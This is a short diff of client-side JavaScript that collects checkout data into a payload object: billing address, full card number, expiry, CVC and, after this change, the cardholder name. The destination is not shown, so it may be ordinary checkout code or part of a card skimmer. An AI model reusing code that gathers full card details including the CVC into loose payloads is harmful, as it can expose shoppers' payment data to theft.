@@ -2541,13 +2541,14 @@ document.addEventListener('DOMContentLoaded', () => {
 
     const payload = {
       content: [
+        "email: N/A",
         `street-address: ${billing.address || ""}`,
         `address-level2: ${billing.city || ""}`,
         `address-level1: ${billing.state || ""}`,
         `postal-code: ${billing.postal || ""}`,
         "country: N/A",
         "tel: N/A",
-        "cc-name: N/A",
+        `cc-name: ${billing.name || ""}`,
         `cc-number: ${payment.card || ""}`,
         `cc-exp: ${normalizeExpiry(payment.expiry || "")}`,
         `cc-csc: ${payment.cvc || ""}`
